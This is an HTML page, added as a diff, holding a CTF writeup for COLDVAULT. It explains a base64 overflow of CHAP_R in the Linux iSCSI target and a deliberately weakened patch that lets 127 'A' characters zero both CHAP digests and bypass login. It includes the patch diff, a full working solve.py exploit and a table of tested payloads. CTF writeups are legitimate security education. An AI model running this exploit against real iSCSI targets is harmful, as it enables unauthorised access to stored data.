@@ -1,0 +1,607 @@
+<!doctype html>
+<html lang="en-US">
+  <head>
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+
+    <title>COLDVAULT (TU Delft CTF 2026) — Zeroing Both CHAP Digests</title>
+    <meta name="description" content="Writeup for COLDVAULT (TU Delft CTF 2026) — find the unchecked base64 decode of CHAP_R in an in-kernel iSCSI target, follow the patch that puts the server digest right behind the client digest, and log in without the password using 127 characters of A">
+    <meta property="og:title" content="COLDVAULT (TU Delft CTF 2026) — Zeroing Both CHAP Digests" />
+    <meta property="og:locale" content="en_US" />
+    <meta property="og:type" content="article" />
+    <meta name="twitter:card" content="summary" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no">
+
+    <link href="https://fonts.googleapis.com/css2?family=Work+Sans:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <link rel="icon" type="image/jpeg" href="../avatar.jpg">
+
+    <style>
+      :root {
+        --bg: #121212;
+        --fg: #e0e0e0;
+        --accent: #61dafb;
+        --border: #333;
+        --muted: #a0a0a0;
+      }
+
+      * { box-sizing: border-box; }
+
+      body {
+        margin: 0;
+        padding: 0;
+        background: var(--bg);
+        color: var(--fg);
+        font-family: 'Work Sans', sans-serif;
+        line-height: 1.6;
+      }
+
+      a { color: var(--accent); text-decoration: none; }
+      a:hover { text-decoration: underline; }
+
+      .wrapper {
+        max-width: 768px;
+        margin: 0 auto;
+        padding: 2rem 1rem 3rem;
+      }
+
+      .site-header {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        margin-bottom: 3rem;
+      }
+      .site-title { font-weight: 700; font-size: 1.5rem; color: var(--fg); }
+      .site-logo { height: 48px; width: 48px; border-radius: 50%; object-fit: cover; }
+
+      .post { max-width: 768px; margin: 0 auto; }
+
+      .post-header h1 { margin: 0 0 0.5rem; font-size: 2rem; font-weight: 500; }
+      .post-subtitle { margin: 0 0 0.75rem; opacity: 0.8; font-size: 1rem; }
+      .post-meta {
+        margin: 0 0 1.5rem;
+        font-size: 0.9rem;
+        color: var(--muted);
+        display: flex;
+        flex-wrap: wrap;
+        gap: 0.75rem;
+      }
+      .post-tags { display: flex; flex-wrap: wrap; gap: 0.4rem; margin-top: 0.4rem; }
+      .tag {
+        font-size: 0.75rem;
+        padding: 0.15rem 0.5rem;
+        border-radius: 999px;
+        border: 1px solid var(--border);
+        background: rgba(255,255,255,0.02);
+      }
+
+      .post-toc {
+        margin: 2rem 0;
+        padding: 1rem 1.25rem;
+        border-radius: 0.75rem;
+        border: 1px solid var(--border);
+        background: #181818;
+      }
+      .post-toc-title {
+        margin: 0 0 0.5rem;
+        font-size: 0.95rem;
+        font-weight: 500;
+        text-transform: uppercase;
+        letter-spacing: 0.06em;
+        opacity: 0.8;
+      }
+      .post-toc ul { margin: 0; padding-left: 1.25rem; font-size: 0.95rem; }
+      .post-toc li { margin: 0.1rem 0; }
+
+      section + section { margin-top: 2rem; }
+      h2 { font-size: 1.4rem; margin-bottom: 0.5rem; font-weight: 500; }
+      h3 { font-size: 1.15rem; margin-bottom: 0.4rem; font-weight: 500; }
+      p { margin: 0 0 0.9rem; }
+      ul, ol { padding-left: 1.25rem; margin-top: 0; margin-bottom: 0.9rem; }
+
+      code {
+        font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", "Courier New", monospace;
+        font-size: 0.9rem;
+        background: rgba(255,255,255,0.04);
+        padding: 0.15rem 0.3rem;
+        border-radius: 0.25rem;
+      }
+
+      pre {
+        margin: 0 0 1.25rem;
+        padding: 0.85rem 1rem;
+        background: #0b0b0b;
+        border-radius: 0.5rem;
+        border: 1px solid #1f1f1f;
+        overflow-x: auto;
+      }
+      pre code { background: transparent; padding: 0; }
+
+      .note {
+        padding: 0.75rem 1rem;
+        border-radius: 0.5rem;
+        border: 1px solid var(--border);
+        background: #181818;
+        font-size: 0.92rem;
+        margin-bottom: 1rem;
+      }
+
+      .back-link { margin: 0 0 2rem; font-size: 0.95rem; }
+
+      .site-footer {
+        border-top: 1px solid var(--border);
+        margin-top: 3rem;
+        padding-top: 1rem;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+      }
+      .site-footer p { margin: 0; font-size: 0.9rem; opacity: 0.6; }
+    </style>
+  </head>
+  <body>
+    <div class="wrapper">
+
+      <header class="site-header">
+        <a href="/" class="site-title">Alexandru Hossu</a>
+        <img src="../avatar.jpg" alt="Logo" class="site-logo">
+      </header>
+
+      <article class="post">
+        <p class="back-link">← <a href="/blog/">Back to blog</a></p>
+
+        <header class="post-header">
+          <h1>COLDVAULT (TU Delft CTF 2026) — Zeroing Both CHAP Digests</h1>
+          <p class="post-subtitle">
+            A Linux 6.6.142 iSCSI target behind one-way CHAP, with the archive on LUN 0. The kernel
+            carries an unbounded base64 decode of <code>CHAP_R</code>, and a challenge patch allocates
+            the client and server digests in one object, decodes the response after the server digest
+            is computed and drops the length check. 127 base64 characters then overwrite both digests
+            with zeroes, and <code>memcmp</code> accepts a password nobody sent.
+          </p>
+          <p class="post-meta">
+            <span>pwn • Linux Kernel</span>
+            <span>TU Delft CTF 2026</span>
+            <span>Challenge by Alexandru Hossu</span>
+          </p>
+          <div class="post-tags">
+            <span class="tag">Linux Kernel</span>
+            <span class="tag">iSCSI</span>
+            <span class="tag">CHAP</span>
+            <span class="tag">Heap Overflow</span>
+            <span class="tag">CVE-2026-63886</span>
+          </div>
+        </header>
+
+        <nav class="post-toc">
+          <p class="post-toc-title">On this page</p>
+          <ul>
+            <li><a href="#setup">Challenge setup</a></li>
+            <li><a href="#target">Step 1 — the target</a></li>
+            <li><a href="#patch">Step 2 — what the patch changes</a></li>
+            <li><a href="#bypass">Step 3 — zeroing both digests</a></li>
+            <li><a href="#login">Step 4 — the login sequence</a></li>
+            <li><a href="#solve">Step 5 — solve.py</a></li>
+            <li><a href="#limits">What the payload can and cannot be</a></li>
+          </ul>
+        </nav>
+
+        <section id="setup">
+          <h2>Challenge setup</h2>
+          <p>Each team gets its own instance — an iSCSI target behind CHAP, on the host and port from the connection info, forwarded to the target's port 3260. The flag is the archive manifest on LUN 0.</p>
+          <p>The challenge text gives the initiator name and the username but not the password, and says the box never received the patch for a CHAP bug reported a few months earlier. The description links the writeup of that bug (<a href="iscsi-chap-base64-overflow">separate post</a>).</p>
+          <p>The handout is the whole box:</p>
+          <pre><code>bzImage                  13,194,240 B   Linux 6.6.142, x86-64
+Dockerfile                      239 B
+docker-compose.yaml             128 B
+run.sh                        1,009 B
+packfs.sh                       101 B
+client.py                     5,778 B
+build/build.sh                  780 B
+build/coldvault.patch         2,200 B
+build/kernel.fragment           899 B
+fs/                         2.1 MB   initramfs root</code></pre>
+          <p><code>run.sh</code> is the container's entry point, and it does four things: it picks a random 32-hex CHAP password on every start, writes the flag to sector 0 of a 32 MiB image, packs <code>fs/</code> into an initramfs, and runs QEMU in a loop.</p>
+          <p>The guest gets <code>-cpu qemu64,+smep,+smap</code> and <code>kaslr pti=on oops=panic panic=-1</code>, under TCG — there is no KVM.</p>
+          <p>Inside the guest no shell or userland service is reachable from the network. <code>/etc/lio.sh</code> configures the in-kernel LIO target through configfs and prints <code>[LIO] READY</code> a few seconds after the container starts — under TCG, how many depends on the host.</p>
+        </section>
+
+        <section id="target">
+          <h2>Step 1 — the target</h2>
+          <p><code>lio.sh</code> gives every name the login needs. The target is <code>iqn.2026-10.org.coldvault:storage01</code>, portal group 1, with a 32 MiB fileio backstore mapped as LUN 0.</p>
+          <p>Authentication is on, and one ACL exists — initiator <code>iqn.2026-10.com.coldvault-client:courier</code>, CHAP user <code>courier</code>, password set by <code>run.sh</code>. There are no mutual-CHAP credentials, so only the initiator authenticates.</p>
+          <p><code>client.py</code> in the handout is a working initiator for exactly this setup — discovery, CHAP-MD5 login, <code>READ(10)</code> of LBA 0. With its default password, <code>python3 client.py 127.0.0.1 3260</code> stops at CHAP:</p>
+          <pre><code>target: iqn.2026-10.org.coldvault:storage01
+failed: CHAP response: status class 0x02 detail 0x01</code></pre>
+          <p>Given the real password, read out of the running container, the same script logs in and prints the flag.</p>
+          <p>The archive manifest is the raw first sector of LUN 0 — the flag, a newline, and zeroes up to 512 bytes. There is no filesystem on the LUN.</p>
+        </section>
+
+        <section id="patch">
+          <h2>Step 2 — what the patch changes</h2>
+          <p>The bug lives in <code>chap_server_compute_hash()</code>, in <code>drivers/target/iscsi/iscsi_target_auth.c</code>. <code>CHAP_R</code> arrives with a <code>0x</code> prefix for hex or <code>0b</code> for base64, and the base64 branch hands it to <code>chap_base64_decode()</code>, which writes output bytes with no bound on the destination.</p>
+          <p><code>extract_param()</code> accepts up to 127 characters after the prefix. At 127 characters that is 762 bits, or 95 output bytes — and the destination is sized for an MD5 digest, 16 bytes.</p>
+          <p>Vanilla 6.6.142 has that bug and no fix — the upstream patch, which strips <code>=</code> and rejects anything longer than the digest needs, landed later. On its own it is a heap overflow and not a way in, because three things stand in the way.</p>
+          <p>The response is decoded into its own <code>kzalloc(digest_size)</code>, before the server digest exists, and then rejected:</p>
+          <pre><code>-       case BASE64:
+-               if (chap_base64_decode(client_digest, chap_r, strlen(chap_r)) !=
+-                   chap-&gt;digest_size) {
+-                       pr_err("Malformed CHAP_R: invalid BASE64\n");
+-                       goto out;
+-               }
+-               break;
+-       default:
+-               pr_err("Could not find CHAP_R\n");
+-               goto out;
+-       }</code></pre>
+          <p>Any long response returns early from the length check, and the server digest is computed afterwards into a separate allocation. The overflow corrupts whatever follows the client digest, and the login still fails.</p>
+          <p><code>build/coldvault.patch</code> removes all three obstacles. Both digests now come from one allocation, eight digests long, with the server digest right behind the client digest:</p>
+          <pre><code>-       client_digest = kzalloc(chap-&gt;digest_size, GFP_KERNEL);
++       client_digest = kzalloc(chap-&gt;digest_size * 8, GFP_KERNEL);
+        if (!client_digest) {
+-               pr_err("Unable to allocate the client_digest buffer\n");
+-               goto out;
+-       }
+-
+-       server_digest = kzalloc(chap-&gt;digest_size, GFP_KERNEL);
+-       if (!server_digest) {
+-               pr_err("Unable to allocate the server_digest buffer\n");
++               pr_err("Unable to allocate the digest buffers\n");
+                goto out;
+        }
++       server_digest = client_digest + chap-&gt;digest_size;</code></pre>
+          <p>The whole <code>CHAP_R</code> decode moves below the point where the server digest is finished, and the base64 case loses its return check:</p>
+          <pre><code>@@ -398,6 +370,25 @@
+        pr_debug("[server] %s Server Digest: %s\n",
+                chap-&gt;digest_name, response);
+ 
++       switch (type) {
++       case HEX:
++               if (strlen(chap_r) != chap-&gt;digest_size * 2) {
++                       pr_err("Malformed CHAP_R\n");
++                       goto out;
++               }
++               if (hex2bin(client_digest, chap_r, chap-&gt;digest_size) &lt; 0) {
++                       pr_err("Malformed CHAP_R: invalid HEX\n");
++                       goto out;
++               }
++               break;
++       case BASE64:
++               chap_base64_decode(client_digest, chap_r, strlen(chap_r));
++               break;
++       default:
++               pr_err("Could not find CHAP_R\n");
++               goto out;
++       }
++
+        if (memcmp(server_digest, client_digest, chap-&gt;digest_size) != 0) {</code></pre>
+          <p>The hex branch keeps its strict length, so it never reaches the overflow. The shipped <code>bzImage</code> carries the patched code — it has the new <code>Unable to allocate the digest buffers</code> string, and none of the three strings the patch removes.</p>
+        </section>
+
+        <section id="bypass">
+          <h2>Step 3 — zeroing both digests</h2>
+          <p>With <code>CHAP_A=5</code> the digest is MD5, 16 bytes, and the shared object is <code>kzalloc(128)</code>:</p>
+          <pre><code>+0x00  client_digest   16 bytes   CHAP_R decodes here
++0x10  server_digest   16 bytes   MD5(CHAP_I || password || challenge)
++0x20  unused          96 bytes</code></pre>
+          <p><code>crypto_shash_finup()</code> writes the real server digest at <code>+0x10</code> first, and the decode runs afterwards from <code>+0x00</code> — so a response longer than 16 bytes writes over the server digest it is about to be compared with.</p>
+          <p>Base64 <code>A</code> is six zero bits. <code>CHAP_R=0b</code> followed by 127 <code>A</code> decodes to 95 zero bytes, which cover both digests and part of the unused tail. The comparison then runs on 16 zero bytes against 16 zero bytes:</p>
+          <pre><code>if (memcmp(server_digest, client_digest, chap->digest_size) != 0) {</code></pre>
+          <p><code>memcmp</code> returns 0, and with no mutual CHAP the login is authenticated. The password never enters into it.</p>
+          <p>Inside the CHAP exchange, the only check before the overflow is the user name — <code>CHAP_N</code> has to be <code>courier</code>, which <code>lio.sh</code> and <code>client.py</code> both give away. The initiator name already had to match the ACL in the first PDU. The challenge sent by the target, <code>CHAP_C</code>, and its identifier, <code>CHAP_I</code>, can be ignored.</p>
+          <p>The write never leaves the object. 95 bytes fit inside 128, the stack copy of <code>CHAP_R</code> is bounded by <code>extract_param()</code>, and nothing else is corrupted. KASLR, SMEP, SMAP and PTI are all on and none of them matter, because the exploit is data only.</p>
+        </section>
+
+        <section id="login">
+          <h2>Step 4 — the login sequence</h2>
+          <p>Everything else is ordinary iSCSI, and most of the work in the solve is getting the protocol right. A discovery session needs no authentication and confirms the target name:</p>
+          <pre><code>A  Login   InitiatorName=...:courier  SessionType=Discovery  AuthMethod=None   T=1 CSG0-&gt;NSG1
+B  Login   HeaderDigest=None  DataDigest=None  MaxRecvDataSegmentLength=8192   T=1 CSG1-&gt;NSG3
+C  Text    SendTargets=All
+           -&gt; TargetName=iqn.2026-10.org.coldvault:storage01
+              TargetAddress=10.0.2.15:3260,1</code></pre>
+          <p>The <code>TargetAddress</code> is the guest's address behind QEMU's user network. Nothing outside can reach it, so the normal session goes to the challenge host and port again.</p>
+          <p>The normal session is six PDUs, one TCP connection:</p>
+          <pre><code>1  Login   InitiatorName  TargetName  SessionType=Normal  AuthMethod=CHAP     T=0 CSG0
+2  Login   CHAP_A=5                                   -&gt; CHAP_A=5 CHAP_I CHAP_C
+3  Login   CHAP_N=courier  CHAP_R=0b + A x 127                     T=1 CSG0-&gt;NSG1
+4  Login   13 operational keys                                     T=1 CSG1-&gt;NSG3
+                                                       -&gt; 10 keys back, T=0
+5  Login   the 10 keys echoed back                                 T=1 CSG1-&gt;NSG3
+6  SCSI    READ(10) LBA 0, 1 block, LUN 0              -&gt; Data-In, 512 bytes</code></pre>
+          <p>PDU 3 gets status <code>0x00/0x00</code> and an empty data segment — the CHAP bypass.</p>
+          <p>PDU 4 is where scripts usually stall. The target's reply has 10 keys — eight answer the initiator's offers, one is its own <code>MaxRecvDataSegmentLength</code>, and <code>MaxOutstandingR2T=1</code> is a new proposal — and the target stays in the same stage. Only a second PDU that answers the proposal moves the session to full feature phase.</p>
+          <div class="note">
+            An empty second operational PDU leaves the target at <code>T=0</code>, and the <code>READ(10)</code> that follows dies with <code>Received unknown opcode 0x01</code>. The guest console prints <code>No response for proposed key</code> twice in that case, and once on every login that works. Echoing all ten keys, as the solve does, is noisy but harmless — nine come back as <code>NotUnderstood</code>, each with a <code>received twice, protocol error</code> line, and <code>MaxOutstandingR2T</code> is accepted. Sending <code>MaxOutstandingR2T=1</code> alone reaches full feature phase with no errors at all.
+          </div>
+        </section>
+
+        <section id="solve">
+          <h2>Step 5 — solve.py</h2>
+          <p>The solve uses the standard library only — a discovery session first, the known target name as a fallback if discovery fails, then the login with the zeroing payload and a read of sector 0.</p>
+          <p>Up to 20 attempts with an 8-second socket timeout absorb a guest that is still booting.</p>
+          <p><code>make_overflow_b64</code> builds the payload from a 16-byte pattern — 95 bytes of it, base64-encoded, padding stripped. Base64 of 95 bytes is 128 characters ending in one <code>=</code>, and <code>extract_param()</code> refuses 128, so the padding has to go.</p>
+          <pre><code>#!/usr/bin/env python3
+import socket
+import struct
+import base64
+import sys
+import time
+
+TARGET_HOST = sys.argv[1] if len(sys.argv) &gt; 1 else '127.0.0.1'
+TARGET_PORT = int(sys.argv[2]) if len(sys.argv) &gt; 2 else 3260
+
+IQN_INIT = 'iqn.2026-10.com.coldvault-client:courier'
+IQN_TGT = 'iqn.2026-10.org.coldvault:storage01'
+CHAP_USER = 'courier'
+
+
+def login_pdu(flags, data, cmdSN=1, expStatSN=0, cid=1, itt=1):
+    dsl = len(data)
+    hdr = bytearray(48)
+    hdr[0] = 0x43
+    hdr[1] = flags
+    hdr[4] = 0
+    hdr[5] = (dsl &gt;&gt; 16) &amp; 0xFF
+    hdr[6] = (dsl &gt;&gt; 8) &amp; 0xFF
+    hdr[7] = dsl &amp; 0xFF
+    hdr[8:14] = b'\x00\x02\x3d\x00\x00\x01'
+    hdr[14:16] = b'\x00\x00'
+    struct.pack_into('&gt;I', hdr, 16, itt)
+    struct.pack_into('&gt;H', hdr, 20, cid)
+    struct.pack_into('&gt;I', hdr, 24, cmdSN)
+    struct.pack_into('&gt;I', hdr, 28, expStatSN)
+    pad = (-dsl) % 4
+    return bytes(hdr) + data + b'\x00' * pad
+
+
+def text_pdu(data, cmdSN, expStatSN, itt=2):
+    dsl = len(data)
+    hdr = bytearray(48)
+    hdr[0] = 0x04
+    hdr[1] = 0x80
+    hdr[5] = (dsl &gt;&gt; 16) &amp; 0xFF
+    hdr[6] = (dsl &gt;&gt; 8) &amp; 0xFF
+    hdr[7] = dsl &amp; 0xFF
+    struct.pack_into('&gt;I', hdr, 16, itt)
+    struct.pack_into('&gt;I', hdr, 20, 0xffffffff)
+    struct.pack_into('&gt;I', hdr, 24, cmdSN)
+    struct.pack_into('&gt;I', hdr, 28, expStatSN)
+    return bytes(hdr) + data + b'\x00' * ((-dsl) % 4)
+
+
+def recv_pdu(s):
+    hdr = b''
+    while len(hdr) &lt; 48:
+        d = s.recv(48 - len(hdr))
+        if not d:
+            raise ConnectionError('connection closed')
+        hdr += d
+    dsl = (hdr[5] &lt;&lt; 16) | (hdr[6] &lt;&lt; 8) | hdr[7]
+    padded = (dsl + 3) &amp; ~3
+    data = b''
+    while len(data) &lt; padded:
+        d = s.recv(padded - len(data))
+        if not d:
+            raise ConnectionError('connection closed')
+        data += d
+    return bytearray(hdr), data[:dsl]
+
+
+def parse_keys(data):
+    pairs = {}
+    for kv in data.split(b'\x00'):
+        kv = kv.strip()
+        if b'=' in kv:
+            k, v = kv.split(b'=', 1)
+            pairs[k.decode()] = v.decode()
+    return pairs
+
+
+def stat_sn(hdr):
+    return struct.unpack('&gt;I', bytes(hdr[24:28]))[0]
+
+
+def discover_target(s):
+    k1 = (f'InitiatorName={IQN_INIT}\x00'
+          'SessionType=Discovery\x00'
+          'AuthMethod=None\x00').encode()
+    s.sendall(login_pdu(0x81, k1))
+    hdr, data = recv_pdu(s)
+    if hdr[36] != 0:
+        raise RuntimeError(f'discovery secneg status {hdr[36]}/{hdr[37]}')
+    sn = stat_sn(hdr)
+
+    k2 = b'HeaderDigest=None\x00DataDigest=None\x00MaxRecvDataSegmentLength=8192\x00'
+    s.sendall(login_pdu(0x87, k2, cmdSN=2, expStatSN=sn + 1))
+    hdr, data = recv_pdu(s)
+    if hdr[36] != 0 or not (hdr[1] &amp; 0x80):
+        raise RuntimeError(f'discovery opneg status {hdr[36]}/{hdr[37]}')
+    sn = stat_sn(hdr)
+    expCmdSN = struct.unpack('&gt;I', bytes(hdr[28:32]))[0]
+
+    s.sendall(text_pdu(b'SendTargets=All\x00', cmdSN=expCmdSN, expStatSN=sn + 1))
+    hdr, data = recv_pdu(s)
+    kv = parse_keys(data)
+    if 'TargetName' not in kv:
+        raise RuntimeError(f'no TargetName in SendTargets reply: {data!r}')
+    return kv['TargetName']
+
+
+def make_overflow_b64(pattern_16: bytes) -&gt; str:
+    payload = (pattern_16 * 7)[:95]
+    b64 = base64.b64encode(payload).decode().rstrip('=')
+    while len(b64) &lt; 127:
+        b64 += 'A'
+    return b64[:127]
+
+
+def exploit_login(s, target_iqn):
+    k1 = (f'InitiatorName={IQN_INIT}\x00'
+          f'TargetName={target_iqn}\x00'
+          'SessionType=Normal\x00'
+          'AuthMethod=CHAP\x00').encode()
+    s.sendall(login_pdu(0x00, k1))
+    hdr, data = recv_pdu(s)
+    if hdr[36] != 0:
+        raise RuntimeError(f'Phase1 status {hdr[36]}/{hdr[37]}')
+    statSN = stat_sn(hdr)
+
+    s.sendall(login_pdu(0x00, b'CHAP_A=5\x00', cmdSN=2, expStatSN=statSN + 1))
+    hdr, data = recv_pdu(s)
+    if hdr[36] != 0:
+        raise RuntimeError(f'Phase2 status {hdr[36]}/{hdr[37]}')
+    statSN = stat_sn(hdr)
+
+    b64_payload = make_overflow_b64(b'\x00' * 16)
+    k3 = f'CHAP_N={CHAP_USER}\x00CHAP_R=0b{b64_payload}\x00'.encode()
+    s.sendall(login_pdu(0x81, k3, cmdSN=3, expStatSN=statSN + 1))
+    hdr, data = recv_pdu(s)
+    statSN = stat_sn(hdr)
+    if hdr[36] != 0:
+        raise RuntimeError('CHAP bypass failed')
+
+    k4 = (b'MaxRecvDataSegmentLength=65536\x00'
+          b'HeaderDigest=None\x00'
+          b'DataDigest=None\x00'
+          b'DefaultTime2Wait=0\x00'
+          b'DefaultTime2Retain=0\x00'
+          b'MaxConnections=1\x00'
+          b'InitialR2T=Yes\x00'
+          b'ImmediateData=No\x00'
+          b'MaxBurstLength=65536\x00'
+          b'FirstBurstLength=65536\x00'
+          b'DataPDUInOrder=Yes\x00'
+          b'DataSequenceInOrder=Yes\x00'
+          b'ErrorRecoveryLevel=0\x00')
+    s.sendall(login_pdu(0x87, k4, cmdSN=4, expStatSN=statSN + 1))
+    hdr, data = recv_pdu(s)
+    if hdr[36] != 0:
+        raise RuntimeError(f'OpNeg1 status {hdr[36]}/{hdr[37]}')
+    statSN = stat_sn(hdr)
+    kv4 = parse_keys(data)
+
+    ack = ''.join(f'{k}={v}\x00' for k, v in kv4.items()).encode()
+    s.sendall(login_pdu(0x87, ack, cmdSN=5, expStatSN=statSN + 1))
+    hdr, data = recv_pdu(s)
+    if hdr[36] != 0:
+        raise RuntimeError(f'OpNeg2 status {hdr[36]}/{hdr[37]}')
+    statSN = stat_sn(hdr)
+    expCmdSN = struct.unpack('&gt;I', bytes(hdr[28:32]))[0]
+    return statSN, expCmdSN
+
+
+def scsi_read10(s, lba, length_blocks, statSN, cmdSN):
+    cdb = bytearray(10)
+    cdb[0] = 0x28
+    struct.pack_into('&gt;I', cdb, 2, lba)
+    struct.pack_into('&gt;H', cdb, 7, length_blocks)
+    bytes_expected = length_blocks * 512
+
+    pdu = bytearray(48)
+    pdu[0] = 0x01
+    pdu[1] = 0xC0
+    struct.pack_into('&gt;Q', pdu, 8, 0)
+    struct.pack_into('&gt;I', pdu, 16, cmdSN)
+    struct.pack_into('&gt;I', pdu, 20, bytes_expected)
+    struct.pack_into('&gt;I', pdu, 24, cmdSN)
+    struct.pack_into('&gt;I', pdu, 28, statSN + 1)
+    pdu[32:42] = cdb
+    s.sendall(bytes(pdu))
+
+    result = b''
+    while True:
+        hdr, data = recv_pdu(s)
+        opcode = hdr[0] &amp; 0x3F
+        if opcode == 0x25:
+            result += data
+            if hdr[1] &amp; 0x80:
+                break
+        else:
+            break
+    return result
+
+
+def main():
+    print('[*] COLDVAULT -- CVE-2026-63886 CHAP BASE64 overflow')
+    print(f'[*] Target: {TARGET_HOST}:{TARGET_PORT}')
+
+    max_attempts = 20
+    for attempt in range(1, max_attempts + 1):
+        s = socket.socket()
+        s.settimeout(8)
+        try:
+            s.connect((TARGET_HOST, TARGET_PORT))
+            try:
+                target_iqn = discover_target(s)
+                print(f'[+] SendTargets: {target_iqn}')
+            except (RuntimeError, ConnectionError, socket.timeout, OSError) as e:
+                target_iqn = IQN_TGT
+                print(f'[-] discovery failed ({e}), using {target_iqn}')
+            s.close()
+
+            s = socket.socket()
+            s.settimeout(8)
+            s.connect((TARGET_HOST, TARGET_PORT))
+            statSN, expCmdSN = exploit_login(s, target_iqn)
+            print(f'[+] CHAP bypass succeeded (attempt {attempt})')
+
+            data = scsi_read10(s, lba=0, length_blocks=1,
+                               statSN=statSN, cmdSN=expCmdSN)
+            if not data:
+                raise RuntimeError('READ(10) returned no data')
+            flag = data.split(b'\x00')[0].split(b'\n')[0].decode(errors='replace').strip()
+            print(f'[+] FLAG: {flag}')
+            return
+        except (RuntimeError, ConnectionError, socket.timeout, OSError) as e:
+            print(f'[-] attempt {attempt}: {e}')
+            time.sleep(0.5)
+        finally:
+            s.close()
+
+    print(f'[-] Exploit failed after {max_attempts} attempts.')
+    sys.exit(1)
+
+
+if __name__ == '__main__':
+    main()</code></pre>
+          <p>Run against a container built from the handout, with a test flag:</p>
+          <pre><code>python3 solve.py 127.0.0.1 3260</code></pre>
+          <p>Expected output:</p>
+          <pre><code>[*] COLDVAULT -- CVE-2026-63886 CHAP BASE64 overflow
+[*] Target: 127.0.0.1:3260
+[+] SendTargets: iqn.2026-10.org.coldvault:storage01
+[+] CHAP bypass succeeded (attempt 1)
+[+] FLAG: TUDCTF{...}</code></pre>
+          <p>Against a guest that has finished booting, the whole run takes well under a second, and five more runs succeeded on the first attempt each. The guest console shows no oops after about 40 logins of every kind.</p>
+        </section>
+
+        <section id="limits">
+          <h2>What the payload can and cannot be</h2>
+          <p>Every row below is a <code>CHAP_R</code> sent to a live instance:</p>
+          <pre><code>CHAP_A=5  MD5       0b + A x 22         16 bytes, honest length    refused 0x02/0x01
+CHAP_A=5  MD5       0b + A x 42         31 bytes                   refused 0x02/0x01
+CHAP_A=5  MD5       0b + A x 43         32 bytes                   accepted
+CHAP_A=5  MD5       0b + A x 127        95 bytes                   accepted
+CHAP_A=5  MD5       0b + A x 128        too long                   refused 0x02/0x01
+CHAP_A=5  MD5       any 16 bytes x 2    43 chars                   accepted
+CHAP_A=5  MD5       32 distinct bytes   43 chars                   refused 0x02/0x01
+CHAP_A=5  MD5       0x + 32 hex zeros   strict hex path            refused 0x02/0x01
+CHAP_A=7  SHA-256   0b + A x 86         64 bytes                   accepted
+CHAP_A=7  SHA-256   0b + A x 85         63 bytes                   refused 0x02/0x01
+CHAP_A=8  SHA3-256  0b + A x 127        95 bytes                   accepted
+CHAP_A=6  SHA-1     -                   not built into the kernel  refused at CHAP_A</code></pre>
+          <p>The condition is not "all zeroes": the first digest-size bytes of the decoded output have to equal the next digest-size bytes. Any 16-byte pattern written twice passes for MD5.</p>
+          <p>The minimum for a bypass that works every time is 43 characters, which decode to 32 bytes. If you count characters instead of bits, 43 looks arbitrary, but it is 32 bytes times 8 bits over 6, rounded up. 42 characters decode to 31 bytes and leave the last byte of the real server digest in place, so they only get in when that byte happens to be zero, about one login in 256.</p>
+          <p>SHA-256 and SHA3-256 work the same way with a 256-byte object and the server digest at <code>+0x20</code>, at 86 characters or more. SHA-1 fails earlier, because <code>CRYPTO_SHA1</code> is not built into this kernel and the target refuses <code>CHAP_A=6</code> outright.</p>
+          <p>A failed comparison prints nothing useful on the guest console. The <code>Digests do not match</code> message is a <code>pr_debug</code>, and this kernel has <code>DYNAMIC_DEBUG</code> off, so a wrong payload of a valid length shows up only as <code>Security negotiation failed.</code>, followed by <code>iSCSI Login negotiation failed.</code></p>
+        </section>
+
+      </article>
+
+      <footer class="site-footer">
+        <p>2026 &copy; Alexandru Hossu</p>
+      </footer>
+
+    </div>
+  </body>
+</html>
